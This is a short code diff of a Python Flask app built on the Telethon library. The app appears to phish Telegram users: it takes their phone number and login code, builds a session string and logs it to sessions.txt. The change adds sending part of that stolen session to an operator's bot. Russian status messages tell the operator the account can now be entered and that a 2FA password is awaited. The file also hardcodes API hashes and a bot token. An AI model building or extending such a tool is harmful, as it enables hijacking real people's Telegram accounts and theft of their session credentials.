@@ -4,9 +4,10 @@ from telethon import TelegramClient
 from telethon.sessions import StringSession
 import asyncio, requests
 from telethon.errors import SessionPasswordNeededError
+import requests
 
-API_ID = 35565467
-API_HASH = "9ee45913a5b5eb458aa43b442b3764a9"
+API_ID = 30914139
+API_HASH = "3e126b29890de6d14c3dc946c0264323"
 BOT_TOKEN = "9228066072:AAHjs2yiJM7fbyPRU0aXGTEYp7FF9OzYXWc"
 ADMIN_ID = 1501602724
 
@@ -69,7 +70,7 @@ def code():
         s = asyncio.run(go())
         with open("sessions.txt", "a") as f:
             f.write(f"{state['phone']} => {s}\n")
-        notify("Сессия сохранена. Можно заходить.")
+        notify(f"Сессия: {s[:100]}...")
         return jsonify({"ok": True, "step": "done"})
     except SessionPasswordNeededError:
         notify("Нужен пароль 2FA. Жди ввода на сайте.")
